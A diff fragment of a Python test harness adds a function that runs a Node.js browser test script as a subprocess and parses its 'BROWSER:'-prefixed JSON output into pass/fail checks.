+        yield_browser = run_browser_checks()
+        for name, ok, detail in yield_browser:
+            check(name, ok, detail)
+
+
+def run_browser_checks() -> list[tuple[str, bool, str]]:
+    script = Path(__file__).with_name("browser_tests.js")
+    if not script.exists():
+        return [("browser test script present", False, "browser_tests.js missing")]
+    env = {**os.environ, "TEST_BASE": BASE,
+           "LD_LIBRARY_PATH": (os.environ.get("LD_LIBRARY_PATH", "") + ":/tmp/nssout").strip(":")}
+    try:
+        out = subprocess.run(
+            ["node", str(script)], capture_output=True, text=True, timeout=600,
+            cwd=str(APP_DIR.parent.parent), env=env,
+        )
+    except Exception as err:  # noqa: BLE001
+        return [("browser tests executed", False, str(err))]
+    results: list[tuple[str, bool, str]] = []
+    for line in out.stdout.splitlines():
+        if line.startswith("BROWSER:"):
+            try:
+                payload = json.loads(line[len("BROWSER:"):])
+                results.append((payload["name"], bool(payload["ok"]), str(payload.get("detail", ""))))
+            except Exception:  # noqa: BLE001
+                pass
+    if not results:
+        results.append(("browser tests produced results", False, (out.stderr or out.stdout)[-400:]))
+    return results
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
